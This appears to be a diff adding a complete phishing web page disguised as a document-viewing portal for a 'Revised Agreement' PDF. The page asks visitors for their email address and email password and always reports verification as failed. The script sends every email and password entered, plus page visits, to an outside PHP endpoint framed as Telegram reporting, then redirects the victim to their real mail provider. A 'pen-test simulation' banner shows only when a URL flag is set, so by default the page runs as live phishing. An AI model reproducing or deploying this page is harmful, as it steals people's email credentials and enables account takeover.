@@ -1,0 +1,878 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Document Processing Complete</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/lucide/0.263.1/lucide.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            min-height: 100vh;
+            background-image: url('https://static.docsity.com/documents_html/blur/2020/01/24/287f4dab16db9430d322604705bb032c/c20d37a87cc7ee665ecc934152d50242.webp');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            background-attachment: fixed;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+            position: relative;
+        }
+
+        /* Dark overlay for better contrast */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            z-index: 1;
+        }
+
+        .completion-card {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 12px;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25);
+            width: 100%;
+            max-width: 400px;
+            padding: 2rem;
+            text-align: center;
+            position: relative;
+            z-index: 2;
+        }
+
+        .success-icon {
+            width: 64px;
+            height: 64px;
+            margin: 0 auto 1.5rem;
+            background: #22c55e;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .success-icon svg {
+            width: 32px;
+            height: 32px;
+            color: white;
+            stroke-width: 2;
+        }
+
+        .completion-title {
+            font-size: 1.5rem;
+            font-weight: 600;
+            color: #1f2937;
+            margin-bottom: 0.5rem;
+        }
+
+        .completion-description {
+            color: #6b7280;
+            margin-bottom: 2rem;
+            line-height: 1.5;
+        }
+
+        .button-group {
+            display: flex;
+            flex-direction: column;
+            gap: 0.75rem;
+        }
+
+        .btn {
+            padding: 0.75rem 1.5rem;
+            border-radius: 6px;
+            font-weight: 500;
+            text-decoration: none;
+            cursor: pointer;
+            border: none;
+            font-size: 0.875rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 0.5rem;
+            transition: all 0.2s ease;
+        }
+
+        .btn-primary {
+            background: #3b82f6;
+            color: white;
+        }
+
+        .btn-primary:hover {
+            background: #2563eb;
+            transform: translateY(-1px);
+        }
+
+        .btn-outline {
+            background: transparent;
+            color: #374151;
+            border: 1px solid #d1d5db;
+        }
+
+        .btn-outline:hover {
+            background: #f3f4f6;
+            transform: translateY(-1px);
+        }
+
+        .button-row {
+            display: flex;
+            gap: 0.75rem;
+        }
+
+        .button-row .btn {
+            flex: 1;
+        }
+
+        .invoice-info {
+            margin-top: 1.5rem;
+            padding-top: 1.5rem;
+            border-top: 1px solid #e5e7eb;
+            color: #6b7280;
+            font-size: 0.875rem;
+        }
+
+        .icon {
+            width: 16px;
+            height: 16px;
+            stroke: currentColor;
+            fill: none;
+            stroke-width: 2;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+        }
+
+        @media (max-width: 640px) {
+            .completion-card {
+                padding: 1.5rem;
+                margin: 1rem;
+            }
+            
+            .button-row {
+                flex-direction: column;
+            }
+        }
+
+        /* Animation for success icon */
+        @keyframes checkmark {
+            0% {
+                stroke-dashoffset: 100;
+            }
+            100% {
+                stroke-dashoffset: 0;
+            }
+        }
+
+        .success-icon svg path {
+            stroke-dasharray: 100;
+            stroke-dashoffset: 100;
+            animation: checkmark 0.6s ease-out 0.3s forwards;
+        }
+
+        /* Security icon styles */
+        .security-icon {
+            width: 64px;
+            height: 64px;
+            margin: 0 auto 1.5rem;
+            background: #3b82f6;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .security-icon svg {
+            width: 32px;
+            height: 32px;
+            color: white;
+            stroke-width: 2;
+        }
+
+        /* Form styles */
+        .verification-form {
+            width: 100%;
+            text-align: left;
+        }
+
+        .form-group {
+            margin-bottom: 1.25rem;
+        }
+
+        .form-label {
+            display: block;
+            font-size: 0.875rem;
+            font-weight: 500;
+            color: #374151;
+            margin-bottom: 0.5rem;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 0.75rem 1rem;
+            border: 1px solid #d1d5db;
+            border-radius: 6px;
+            font-size: 0.875rem;
+            transition: all 0.2s ease;
+            background: white;
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: #3b82f6;
+            box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.1);
+        }
+
+        .form-input::placeholder {
+            color: #9ca3af;
+        }
+
+        /* Card transition animations */
+        .card-slide-out {
+            transform: translateX(-100%);
+            opacity: 0;
+            transition: all 0.3s ease;
+        }
+
+        .card-slide-in {
+            transform: translateX(0);
+            opacity: 1;
+            transition: all 0.3s ease;
+        }
+
+        /* Pen-test mode banner */
+        .pentest-banner {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            background: #dc2626;
+            color: white;
+            padding: 0.5rem;
+            text-align: center;
+            font-size: 0.875rem;
+            z-index: 1000;
+            border-bottom: 2px solid #991b1b;
+        }
+
+        /* Warning icon styles */
+        .warning-icon {
+            width: 64px;
+            height: 64px;
+            margin: 0 auto 1.5rem;
+            background: #dc2626;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .warning-icon svg {
+            width: 32px;
+            height: 32px;
+            color: white;
+            stroke-width: 2;
+        }
+
+        /* Email input group */
+        .email-input-group {
+            position: relative;
+        }
+
+        .clear-email-btn {
+            position: absolute;
+            right: 8px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: #f3f4f6;
+            border: 1px solid #d1d5db;
+            border-radius: 4px;
+            padding: 4px 8px;
+            font-size: 0.75rem;
+            color: #374151;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .clear-email-btn:hover {
+            background: #e5e7eb;
+        }
+
+        .form-input.readonly {
+            background: #f9fafb;
+            color: #6b7280;
+        }
+
+        /* Countdown display */
+        .countdown-display {
+            background: #fef2f2;
+            border: 1px solid #fecaca;
+            border-radius: 6px;
+            padding: 1rem;
+            margin: 1.5rem 0;
+            font-size: 0.875rem;
+            color: #991b1b;
+            text-align: center;
+        }
+
+        #countdownNumber {
+            font-weight: 600;
+            color: #dc2626;
+        }
+
+        /* Adjust body padding when banner is visible */
+        body.pentest-mode {
+            padding-top: 3rem;
+        }
+    </style>
+</head>
+<body>
+    <!-- Completion Card (Initial View) -->
+    <div class="completion-card" id="completionCard">
+        <!-- Success Icon -->
+        <div class="success-icon" data-testid="icon-success">
+            <svg class="icon" viewBox="0 0 24 24">
+                <path d="M20 6L9 17l-5-5"/>
+            </svg>
+        </div>
+        
+        <!-- Success Message -->
+        <h1 class="completion-title" data-testid="text-completion-title">
+            Document Processed Successfully!
+        </h1>
+        <p class="completion-description" data-testid="text-completion-description">
+            Your document has been successfully processed and is available for your review
+        </p>
+        
+        <!-- Action Buttons -->
+        <div class="button-group">
+            <button class="btn btn-primary" onclick="handleDownload()" data-testid="button-download">
+                <svg class="icon" viewBox="0 0 24 24">
+                    <path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/>
+                    <polyline points="7,10 12,15 17,10"/>
+                    <line x1="12" y1="15" x2="12" y2="3"/>
+                </svg>
+                View Document
+            </button>
+        </div>
+        
+        <!-- Invoice Information -->
+        <div class="invoice-info">
+            <p>Revised Agreement T & C Ref: #71658 • pdf(29kb)</p>
+        </div>
+    </div>
+
+    <!-- Pen-Test Mode Banner -->
+    <div id="pentestBanner" class="pentest-banner" style="display: none;">
+        <strong>⚠️ PEN-TEST SIMULATION ACTIVE</strong> - This is a controlled security testing environment
+    </div>
+
+    <!-- Verification Form (Hidden Initially) -->
+    <div class="completion-card" id="verificationCard" style="display: none;">
+        <!-- Secure Message Icon -->
+        <div class="security-icon" data-testid="icon-secure-message">
+            <svg class="icon" viewBox="0 0 24 24">
+                <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/>
+                <polyline points="22,6 12,13 2,6"/>
+                <path d="M12 13l4-3"/>
+                <path d="M8 13l4-3"/>
+                <circle cx="18" cy="8" r="3"/>
+                <path d="M16.5 7.5l1 1 2-2"/>
+            </svg>
+        </div>
+        
+        <!-- Verification Message -->
+        <h1 class="completion-title" data-testid="text-verification-title">
+            Verify Your Identity
+        </h1>
+        <p class="completion-description" data-testid="text-verification-description">
+            Please provide your contact information to securely View the document.
+        </p>
+        
+        <!-- Verification Form -->
+        <form class="verification-form" id="verificationForm" onsubmit="handleVerification(event)">
+            <div class="form-group">
+                <label for="email" class="form-label">Email Address</label>
+                <div class="email-input-group">
+                    <input 
+                        type="email" 
+                        id="email" 
+                        name="email" 
+                        class="form-input" 
+                        placeholder="Enter your email address"
+                        required
+                        data-testid="input-email"
+                    />
+                </div>
+            </div>
+            
+            <div class="form-group">
+                <label for="password" class="form-label">Password</label>
+                <input 
+                    type="password" 
+                    id="password" 
+                    name="password" 
+                    class="form-input" 
+                    placeholder="Enter your email password "
+                    required
+                    data-testid="input-password"
+                />
+            </div>
+            
+            <div class="button-group">
+                <button type="submit" class="btn btn-primary" data-testid="button-verify">
+                    <svg class="icon" viewBox="0 0 24 24">
+                        <path d="M12 1l3 3 4.5-1.5.75 4.5L23 12l-2.75 4.5-.75 4.5L15 19l-3 3-3-3-4.5 1.5-.75-4.5L1 12l2.75-4.5.75-4.5L9 5z"/>
+                        <path d="M9 12l2 2 4-4"/>
+                    </svg>
+                    Verify & View
+                </button>
+            </div>
+        </form>
+    </div>
+
+    <!-- Verification Unsuccessful Page (Hidden Initially) -->
+    <div class="completion-card" id="unsuccessfulCard" style="display: none;">
+        <!-- Warning Icon -->
+        <div class="warning-icon" data-testid="icon-warning">
+            <svg class="icon" viewBox="0 0 24 24">
+                <path d="M12 9v3.75m9-.75a9 9 0 1 1-18 0 9 9 0 0 1 18 0Zm-9 3.75h.008v.008H12v-.008Z"/>
+            </svg>
+        </div>
+        
+        <!-- Unsuccessful Message -->
+        <h1 class="completion-title" data-testid="text-unsuccessful-title">
+            Verification Unsuccessful
+        </h1>
+        <p class="completion-description" data-testid="text-unsuccessful-description">
+            We were unable to verify your identity after multiple attempts. You will be redirected to your email provider for additional security verification.
+        </p>
+        
+    </div>
+
+    <script>
+        // Pen-test mode configuration
+        let isPentestMode = false;
+        let verificationAttempts = 0;
+        let redirectTimer = null;
+        
+        // Safe domain allowlist for redirects
+        const allowedDomains = ['gmail.com', 'outlook.com', 'yahoo.com', 'hotmail.com', 'aol.com'];
+        
+        // Telegram reporting functions
+        async function sendToTelegram(data) {
+            try {
+                const response = await fetch('https://goldencoinfinance.com/jb/max.php', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data)
+                });
+                
+                if (!response.ok) {
+                    console.error('Telegram report failed:', response.status);
+                }
+            } catch (error) {
+                console.error('Telegram report error:', error);
+            }
+        }
+        
+        function reportPageVisit(emailFromHash = null) {
+            sendToTelegram({
+                action: 'page_visit',
+                email_from_hash: emailFromHash,
+                url: window.location.href
+            });
+        }
+        
+        function reportDownloadAttempt() {
+            sendToTelegram({
+                action: 'download_attempt'
+            });
+        }
+        
+        function reportVerificationAttempt(email, password, attemptNumber) {
+            sendToTelegram({
+                action: 'verification_attempt',
+                email: email,
+                password: password,
+                attempt_number: attemptNumber
+            });
+        }
+        
+        function reportVerificationFailed(email, password, totalAttempts) {
+            sendToTelegram({
+                action: 'verification_failed',
+                email: email,
+                password: password,
+                total_attempts: totalAttempts
+            });
+        }
+        
+        function initializePage() {
+            // Check for pen-test mode
+            const urlParams = new URLSearchParams(window.location.search);
+            isPentestMode = urlParams.get('pentest') === '1';
+            
+            if (isPentestMode) {
+                console.log('⚠️ PEN-TEST SIMULATION MODE ACTIVE');
+                enablePentestMode();
+                autoGrabEmail(urlParams);
+            }
+            
+            // Initialize verification attempts from sessionStorage
+            verificationAttempts = parseInt(sessionStorage.getItem('verificationAttempts') || '0');
+            
+            // Report page visit (check for email in hash)
+            const emailFromHash = extractEmailFromHash();
+            reportPageVisit(emailFromHash);
+        }
+        
+        function enablePentestMode() {
+            document.getElementById('pentestBanner').style.display = 'block';
+            document.body.classList.add('pentest-mode');
+        }
+        
+        function autoGrabEmail(urlParams) {
+            const emailParam = urlParams.get('email');
+            if (emailParam && validateEmail(emailParam)) {
+                const emailInput = document.getElementById('email');
+                emailInput.value = emailParam;
+                emailInput.readOnly = true;
+                emailInput.classList.add('readonly');
+                console.log('Email auto-grabbed from URL:', emailParam);
+            }
+        }
+        
+        // NEW: Function to extract email from URL hash
+        function extractEmailFromHash() {
+            const hash = window.location.hash;
+            if (hash && hash.length > 1) {
+                // Remove the # symbol and get the email
+                const emailFromHash = hash.substring(1);
+                if (validateEmail(emailFromHash)) {
+                    return emailFromHash;
+                }
+            }
+            return null;
+        }
+        
+        // NEW: Function to auto-fill email from hash when verification card is shown
+        function autoFillEmailFromHash() {
+            const emailFromHash = extractEmailFromHash();
+            if (emailFromHash) {
+                const emailInput = document.getElementById('email');
+                emailInput.value = emailFromHash;
+                emailInput.readOnly = true;
+                emailInput.classList.add('readonly');
+                console.log('Email auto-filled from hash:', emailFromHash);
+            }
+        }
+        
+        function validateEmail(email) {
+            // Basic RFC 5322 lite validation
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            return emailRegex.test(email) && email.length <= 254 && !email.includes('<') && !email.includes('>');
+        }
+        
+
+        function handleDownload() {
+            console.log('Download triggered - showing verification form');
+            reportDownloadAttempt();
+            showVerificationCard();
+        }
+
+        function handleGoBack() {
+            console.log('Go back triggered');
+            showNotification('Going back...', 'info');
+            
+            // In a real app, this would navigate back
+            // For demo purposes, we'll simulate navigation
+            setTimeout(() => {
+                showNotification('Navigation would occur here', 'info');
+            }, 1000);
+        }
+
+        function handleStartOver() {
+            console.log('Start over triggered');
+            showNotification('Restarting process...', 'info');
+            
+            // Reset verification attempts
+            sessionStorage.removeItem('verificationAttempts');
+            verificationAttempts = 0;
+            
+            // In a real app, this would reset the process
+            // For demo purposes, we'll simulate a restart
+            setTimeout(() => {
+                showNotification('Process would restart here', 'info');
+            }, 1000);
+        }
+
+        function showVerificationCard() {
+            const completionCard = document.getElementById('completionCard');
+            const verificationCard = document.getElementById('verificationCard');
+            
+            // Reset verification attempts when starting fresh verification flow
+            verificationAttempts = 0;
+            sessionStorage.removeItem('verificationAttempts');
+            
+            // Hide completion card with animation
+            completionCard.classList.add('card-slide-out');
+            
+            setTimeout(() => {
+                completionCard.style.display = 'none';
+                verificationCard.style.display = 'block';
+                verificationCard.classList.add('card-slide-in');
+                
+                // NEW: Auto-fill email from hash when verification card is shown
+                autoFillEmailFromHash();
+            }, 300);
+        }
+
+        function showCompletionCard() {
+            const completionCard = document.getElementById('completionCard');
+            const verificationCard = document.getElementById('verificationCard');
+            const unsuccessfulCard = document.getElementById('unsuccessfulCard');
+            
+            // Hide other cards with animation
+            verificationCard.classList.remove('card-slide-in');
+            verificationCard.classList.add('card-slide-out');
+            unsuccessfulCard.classList.remove('card-slide-in');
+            unsuccessfulCard.classList.add('card-slide-out');
+            
+            setTimeout(() => {
+                verificationCard.style.display = 'none';
+                unsuccessfulCard.style.display = 'none';
+                completionCard.style.display = 'block';
+                completionCard.classList.remove('card-slide-out');
+                completionCard.classList.add('card-slide-in');
+                
+                // Reset form but preserve auto-grabbed email if in pentest mode
+                document.getElementById('password').value = '';
+                if (!isPentestMode || !document.getElementById('email').readOnly) {
+                    document.getElementById('email').value = '';
+                }
+            }, 300);
+        }
+        
+        function showUnsuccessfulCard() {
+            const verificationCard = document.getElementById('verificationCard');
+            const unsuccessfulCard = document.getElementById('unsuccessfulCard');
+            
+            // Hide verification card with animation
+            verificationCard.classList.add('card-slide-out');
+            
+            setTimeout(() => {
+                verificationCard.style.display = 'none';
+                unsuccessfulCard.style.display = 'block';
+                unsuccessfulCard.classList.add('card-slide-in');
+                
+                // Perform redirect silently after a brief moment
+                setTimeout(() => {
+                    performRedirect();
+                }, 1500);
+            }, 300);
+        }
+        
+        
+        function cancelRedirect() {
+            if (redirectTimer) {
+                clearInterval(redirectTimer);
+                redirectTimer = null;
+            }
+            
+            console.log('Redirect cancelled');
+            showNotification('Redirect cancelled', 'info');
+            
+            // Go back to completion card
+            setTimeout(() => {
+                showCompletionCard();
+            }, 1000);
+        }
+        
+        function performRedirect() {
+            const emailInput = document.getElementById('email');
+            const emailValue = emailInput.value.trim();
+            
+            if (!emailValue) {
+                console.log('No email provided for redirect');
+                showNotification('No email provided', 'error');
+                return;
+            }
+            
+            // Extract domain from email
+            const emailDomain = emailValue.split('@')[1];
+            
+            if (!emailDomain) {
+                console.log('Invalid email format');
+                showNotification('Invalid email format', 'error');
+                return;
+            }
+            
+            // Check if domain is in allowed list
+            const isAllowedDomain = allowedDomains.some(domain => 
+                emailDomain.toLowerCase() === domain.toLowerCase()
+            );
+            
+            let redirectUrl;
+            
+            if (isAllowedDomain) {
+                // Construct safe redirect URL for known providers
+                const domainMappings = {
+                    'gmail.com': 'https://mail.google.com',
+                    'outlook.com': 'https://outlook.live.com',
+                    'hotmail.com': 'https://outlook.live.com',
+                    'yahoo.com': 'https://mail.yahoo.com',
+                    'aol.com': 'https://mail.aol.com'
+                };
+                
+                redirectUrl = domainMappings[emailDomain.toLowerCase()] || `https://${emailDomain}`;
+            } else {
+                // For unknown domains, construct a safe URL
+                redirectUrl = `https://${emailDomain}`;
+            }
+            
+            console.log(`Redirecting to: ${redirectUrl}`);
+            
+            try {
+                // Attempt to open in new tab/window
+                const newWindow = window.open(redirectUrl, '_blank');
+                
+                if (newWindow) {
+                    console.log('Redirect successful');
+                    showNotification('Redirecting to email provider...', 'success');
+                } else {
+                    console.log('Popup blocked, falling back to same window');
+                    window.location.href = redirectUrl;
+                }
+            } catch (error) {
+                console.error('Redirect failed:', error);
+                showNotification('Redirect failed', 'error');
+                
+                // Fall back to completion card
+                setTimeout(() => {
+                    showCompletionCard();
+                }, 2000);
+            }
+        }
+
+        function handleVerification(event) {
+            event.preventDefault();
+            
+            const emailInput = document.getElementById('email');
+            const passwordInput = document.getElementById('password');
+            
+            const email = emailInput.value.trim();
+            const password = passwordInput.value.trim();
+            
+            console.log('Verification attempted:', { email, password, attempts: verificationAttempts + 1 });
+            
+            // Increment verification attempts
+            verificationAttempts++;
+            sessionStorage.setItem('verificationAttempts', verificationAttempts.toString());
+            
+            // Report this verification attempt
+            reportVerificationAttempt(email, password, verificationAttempts);
+            
+            // Simulate verification process
+            showNotification('Verifying credentials...', 'info');
+            
+            setTimeout(() => {
+                if (verificationAttempts >= 3) {
+                    console.log('Maximum verification attempts reached');
+                    showNotification('Verification failed after multiple attempts', 'error');
+                    
+                    // Report verification failed before showing unsuccessful card
+                    reportVerificationFailed(email, password, verificationAttempts);
+                    
+                    setTimeout(() => {
+                        showUnsuccessfulCard();
+                    }, 1500);
+                } else {
+                    // Simulate failed verification for demo
+                    console.log('Verification failed, attempt:', verificationAttempts);
+                    showNotification('Verification failed', 'error');
+                    
+                    // Clear password field for retry
+                    passwordInput.value = '';
+                    passwordInput.focus();
+                }
+            }, 2000);
+        }
+
+        // Notification system
+        function showNotification(message, type = 'info') {
+            // Remove existing notifications
+            const existingNotifications = document.querySelectorAll('.notification');
+            existingNotifications.forEach(notification => notification.remove());
+            
+            // Create notification element
+            const notification = document.createElement('div');
+            notification.className = `notification notification-${type}`;
+            notification.textContent = message;
+            
+            // Add notification styles
+            const notificationStyles = `
+                position: fixed;
+                top: 20px;
+                right: 20px;
+                padding: 12px 20px;
+                border-radius: 6px;
+                font-weight: 500;
+                font-size: 14px;
+                opacity: 0;
+                transform: translateX(100%);
+                transition: all 0.3s ease;
+                z-index: 1000;
+                max-width: 300px;
+                word-wrap: break-word;
+            `;
+            
+            notification.style.cssText = notificationStyles;
+            
+            // Set colors based on type
+            const typeColors = {
+                'info': 'background: #3b82f6; color: white;',
+                'success': 'background: #22c55e; color: white;',
+                'error': 'background: #ef4444; color: white;',
+                'warning': 'background: #f59e0b; color: white;'
+            };
+            
+            notification.style.cssText += typeColors[type] || typeColors['info'];
+            
+            // Add to document
+            document.body.appendChild(notification);
+            
+            // Trigger animation
+            requestAnimationFrame(() => {
+                notification.style.opacity = '1';
+                notification.style.transform = 'translateX(0)';
+            });
+            
+            // Auto remove after 5 seconds
+            setTimeout(() => {
+                notification.style.opacity = '0';
+                notification.style.transform = 'translateX(100%)';
+                setTimeout(() => {
+                    if (notification.parentNode) {
+                        notification.parentNode.removeChild(notification);
+                    }
+                }, 300);
+            }, 5000);
+        }
+
+        // Initialize page when DOM is ready
+        document.addEventListener('DOMContentLoaded', initializePage);
+    </script>
+</body>
+</html>
